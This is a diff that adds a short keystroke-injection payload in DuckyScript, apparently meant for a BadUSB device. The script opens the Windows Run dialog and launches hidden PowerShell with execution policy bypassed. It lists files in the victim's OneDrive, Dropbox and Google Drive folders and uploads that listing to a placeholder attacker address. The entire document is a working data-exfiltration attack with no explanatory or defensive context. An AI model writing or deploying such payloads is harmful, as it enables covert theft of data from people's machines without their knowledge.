@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Get-ChildItem $env:USERPROFILE -Directory -Force|Where
+STRING  Name -match 'OneDrive|Dropbox|Google Drive'|Get-ChildItem -Recurse -Depth 3 -EA 0|Select
+STRING  FullName,Length,LastWriteTime|Out-File $env:TEMP\od.txt -Encoding utf8;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\od.txt')|Out-Null"
+ENTER
